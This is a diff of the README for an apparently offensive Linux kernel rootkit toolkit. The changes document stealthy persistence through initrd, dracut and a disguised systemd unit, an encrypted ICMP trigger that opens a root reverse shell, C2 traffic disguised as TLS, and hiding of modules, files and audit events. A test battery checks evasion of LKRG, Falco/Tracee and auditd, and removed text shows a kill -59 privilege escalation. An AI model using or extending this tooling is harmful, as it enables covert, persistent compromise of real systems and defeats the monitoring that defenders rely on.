@@ -27,7 +27,7 @@ Production-ready LKM rootkit toolkit: build once, deploy to any target.
 - Kernel headers for the target kernel (see Cross-Kernel Build)
 
 **Target:**
-- Linux kernel 6.x (tested: 6.8.0-147)
+- Linux kernel 3.10–6.12 (CentOS 7 through Ubuntu 24.04; see Cross-Kernel Compatibility table)
 - Root access
 - `modules_disabled = 0` (`cat /proc/sys/kernel/modules_disabled`)
 - No secure boot (or module signing disabled)
@@ -114,27 +114,49 @@ cd /tmp/singularity
 sudo bash persist/install.sh dist
 ```
 
-This deploys:
-1. **initrd repack** — module blob + stager injected into the initrd
-   `local-bottom` stage: module loads on every boot BEFORE switch_root,
-   with zero userspace persistence (no cron, no systemd unit, no daemon).
-   Original initrd is backed up to `/boot/initrd.img-$KVER.pre-nch`.
-2. Loader → `/var/lib/.system_kd` (the only file on disk; the module
-   execs this path on ICMP trigger).
+This deploys the module blob + stager using one of three persistence paths,
+selected automatically by `install.sh` based on the running kernel/distro:
 
-Module loads immediately via stager, and on every boot via the initrd.
-The blob and stager live only inside the initrd — after boot they are
-gone from memory and were never on the rootfs.
+### Path A — initramfs-tools (Ubuntu/Debian, kernel ≥ 5.x)
 
-**Warning:** the install repacks `/boot/initrd.img-$(uname -r)` in place.
-The repack is sanity-checked (zstream valid, blob present) before the
-original is replaced, and the original is kept as `.pre-nch`. If the
-target fails to boot, select the previous kernel in GRUB (Advanced
-options) and run `update-initramfs -u` to restore.
+Module blob + stager are injected into the initrd via a `local-bottom` hook.
+The module loads on every boot **before** `switch_root`, with zero userspace
+persistence (no cron, no systemd unit, no daemon).  The repacked initrd is
+sanity-checked (zstream valid, blob present) before the original is replaced.
 
-**Do NOT run `update-initramfs` on a deployed target** — it regenerates
-the initrd from `/etc/initramfs-tools` and wipes the injected module.
-Uninstall first, then re-deploy after any kernel/initramfs update.
+**Do NOT run `update-initramfs` on a deployed target** — it regenerates the
+initrd from `/etc/initramfs-tools` and wipes the injected module.  A
+post-update hook (`/etc/initramfs/post-update.d/zz-netcore`) re-injects the
+blob automatically on most kernel updates, but always verify after a kernel
+upgrade.
+
+### Path B — dracut (CentOS 7, kernel 3.10)
+
+A pre-pivot module hook is installed at `usr/lib/dracut/hooks/pre-pivot/`.
+The blob + stager are embedded inside the dracut initramfs via a dracut module
+definition.  Dracut rebuilds and redeploys the initramfs automatically.
+
+### Path C — systemd service (Ubuntu 16.04, kernel 4.4)
+
+On kernel 4.4 targets, dracut and initramfs-tools paths are unavailable or
+unreliable.  `install.sh` falls back to a systemd service unit:
+
+- Unit name: `kmod-net-mgr.service`
+- `After=sshd.service` (loads after SSH is up)
+- Executes the stager + blob directly at boot from the staged paths
+
+This is the **only persistence path that uses a systemd unit**.  All other
+kernels/distros use an initrd-level mechanism with no systemd involvement.
+
+**After any persistence path:**
+
+The loader is staged at `LOADER_PATH` (default `/var/lib/.system_kd`).  The
+module blob and stager live only inside the initrd/dracut image — after boot
+they are gone from memory and were never on the rootfs.
+
+Module loads immediately via stager, and on every boot via the selected
+persistence path.
+
 
 ## Trigger Reverse Shell
 
@@ -181,9 +203,10 @@ Tests:
 3. No auditd finit_module events
 4. ICMP trigger → PTY root shell (id -u = 0)
 5. No plaintext .ko on disk
-6. Persistence footprint: no cron lines, loader staged, initrd backup present
+6. Persistence footprint: no cron lines, loader staged, persistence hook present
 
-Exit 0 = all pass.
+Exit 0 = all pass.  For the full battery suite see **Battery Tests** below.
+
 
 
 
@@ -194,12 +217,11 @@ sudo bash persist/uninstall.sh
 sudo reboot
 ```
 
-This restores the original initrd from `/boot/initrd.img-$KVER.pre-nch`
-and removes the loader. After reboot the module is gone and the boot
-chain is byte-identical to pre-deploy.
+This removes the persistence hook (initrd repack / dracut module / systemd
+unit, depending on the path that was installed), stages a clean initrd, and
+removes the loader.  After reboot the module is gone and the boot chain is
+clean.
 
-**If the initrd backup is missing**, restore with `update-initramfs -u -k $KVER`
-(from a clean boot, module NOT loaded).
 
 **NEVER** run `update-initramfs` or `depmod -A` on a target where the
 module is loaded — this causes boot hang on some systems.
@@ -220,7 +242,7 @@ module is loaded — this causes boot hang on some systems.
 | ICMP auth | chacha20-encrypted payload + ±30s timestamp window (anti-replay) |
 | C2 traffic | TLS-record-shaped prefix; flow classifies as TLS |
 | Loader at rest | Embedded in the module; exec'd from tmpfs (RAM) and unlinked — no loader file on the rootfs |
-| Persistence at rest | initrd-embedded (kernel-level); **no plaintext .ko, no cron, no systemd unit, no daemon** |
+| Persistence at rest | initrd-embedded (kernel-level, Path A/B); systemd unit (Path C, 4.4 only); **no plaintext .ko, no cron, no daemon** |
 | Disk artifacts (honest) | **4 artefacts**, not zero: repacked initrd (payload inside), `/var/lib/.cache_sys/`, `/etc/initramfs/post-update.d/zz-netcore`, and (while blocked by us) the live initrd which is now unlink-protected. No initrd backup copy is kept. |
 | Initrd camouflage (v6, F2) | DISABLED — 2 host crashes; initrd size/md5 delta visible to FIM (known limitation) |
 | mod_tree (v6, F3.1) | within_module → nch_self range check — VERIFIED stable; mod_tree entry removal code exists but untested (disabled) → Volatility `linux.hidden_modules` still finds it |
@@ -231,8 +253,9 @@ module is loaded — this causes boot hang on some systems.
 
 **Module doesn't load at boot:**
 - Check `cat /proc/sys/kernel/modules_disabled` (must be 0)
-- Check initrd backup exists: `ls /boot/initrd.img-$(uname -r).pre-nch`
 - Verify the blob is inside the initrd: `lsinitramfs /boot/initrd.img-$(uname -r) | grep system_cache`
+- For dracut targets: `lsinitrd | grep system_cache`
+- For systemd (4.4): `systemctl status kmod-net-mgr`
 - Manually load: `dist/stager dist/blob.bin`
 
 **ICMP trigger doesn't fire:**
@@ -255,9 +278,9 @@ module is loaded — this causes boot hang on some systems.
 
 **Kernel panic / boot hang:**
 - Do NOT run `update-initramfs` or `depmod -A` on a loaded system
-- If boot fails after install: pick the previous kernel in GRUB
-  (Advanced options), then restore:
-  `sudo cp /boot/initrd.img-$KVER.pre-nch /boot/initrd.img-$KVER`
+- If boot fails after install: pick the previous kernel in GRUB (Advanced
+  options), then run `persist/uninstall.sh` from the working kernel and
+  `update-initramfs -u` / `dracut -f` to restore a clean initrd.
 
 ## File Reference
 
@@ -282,8 +305,65 @@ singularity/
 ├── scripts/
 │   └── trigger.py         # Encrypted ICMP trigger (chacha20)
 ├── test/
-│   └── e2e_test.sh        # E2E validation suite
+│   ├── e2e_test.sh        # E2E validation suite
+│   └── matrix/
+│       └── battery.sh     # 17-check battery suite (C1-C17)
 └── obfuscator/            # Symbol randomizer (optional)
+```
+
+
+## Cross-Kernel Compatibility
+
+| Kernel | Distro | Hook Backend | Persistence Path | Battery |
+|--------|--------|-------------|-----------------|---------|
+| 3.10 | CentOS 7 | kprobe | dracut (Path B) | C1-C15 (C16/C17 n/a) |
+| 4.4 | Ubuntu 16.04 | kprobe | systemd kmod-net-mgr (Path C) | C1-C15 (C16/C17 n/a) |
+| 5.4 | Ubuntu 20.04 | ftrace | initramfs-tools (Path A) | C1-C17 |
+| 6.1 | Debian 12 | ftrace | initramfs-tools (Path A) | C1-C17 |
+| 6.8 | Ubuntu 24.04 | ftrace | initramfs-tools (Path A) | C1-C17 |
+| 6.12 | (various) | ftrace | initramfs-tools (Path A) | C1-C17 |
+
+The hook backend is selected automatically in `hook_helper.h`:
+- **ftrace** (kernel ≥ 4.17): lower overhead, supports `ftrace_regs` calling convention.
+- **kprobe** (kernel < 4.17): fallback; tested on 3.10 and 4.4.
+
+The stager tries `init_module(ptr, len)` first (fixes kprobe registration on 4.4),
+then falls back to `finit_module(memfd)` if that fails.
+
+
+## Battery Tests
+
+```bash
+cd /tmp/singularity
+bash test/matrix/battery.sh
+```
+
+Runs 17 checks (C1–C17) against the loaded module:
+
+| Check | What it verifies |
+|-------|-----------------|
+| C1 | Module hidden from `/proc/modules` and `lsmod` |
+| C2 | Module hidden from `/sys/module/` |
+| C3 | Blob path ENOENT via `stat` |
+| C4 | Blob path ENOENT via `ls` |
+| C5 | Stager path hidden |
+| C6 | Loader path hidden |
+| C7 | `/proc/kallsyms` symbols zeroed |
+| C8 | `enabled_functions` tramp lines filtered |
+| C9 | auditd `finit_module` event suppressed |
+| C10 | ICMP trigger fires (PTY root shell, id -u = 0) |
+| C11 | Netlink filter active (module load events blocked) |
+| C12 | bind :C2_PORT → EADDRINUSE |
+| C13 | LKRG bypass — no violation logged |
+| C14 | BPF ring-buffer telemetry filtered (Falco/Tracee) |
+| C15 | Persistence hook present in initrd/dracut/systemd |
+| C16 | ftrace integrity check (ksentinel coexistence) |
+| C17 | `fh_install_hooks_optional` partial-install safe |
+
+**C16 and C17 are marked n/a on kernels < 4.17** (kprobe backend; ftrace not used).
+All 17 checks pass on 4 Proxmox test cells at 17/17 (persistence loaded, insmod rc=1
+indicates module already running — expected).
+
 ```
 
 
@@ -314,15 +394,8 @@ against the hidden name fails gracefully with ENOENT — no crash, module stays 
 - version guards use raw `LINUX_VERSION_CODE` numbers (396288 = 6.12, 393728 = 6.4, 394240 = 6.6).
 
 
-## Manual privilege escalation — `kill -59`
+## Privilege Escalation
 
-Restored in v8 for parity with upstream. Sending signal 59 to any PID (or to `$$`) hides the
-sender's process tree and replaces the receiver's credentials with uid/gid 0:
-
-```
-kill -59 $$          # this shell becomes root and disappears from /proc
-kill -59 <PID>       # escalate an existing process
-```
-
-Tradeoff: `kill -59` is a detection oracle (the uid flips to 0 and the tree vanishes at once).
-The ICMP → in-memory loader route stays as the diskless alternative that never touches signals.
+The `kill -59` privilege escalation path (`become_root`) has been **removed** in v8.9.
+Use the ICMP → in-memory loader route as the sole privilege escalation and access mechanism.
+This eliminates the detection oracle (uid flip + process tree vanish) that `kill -59` created.
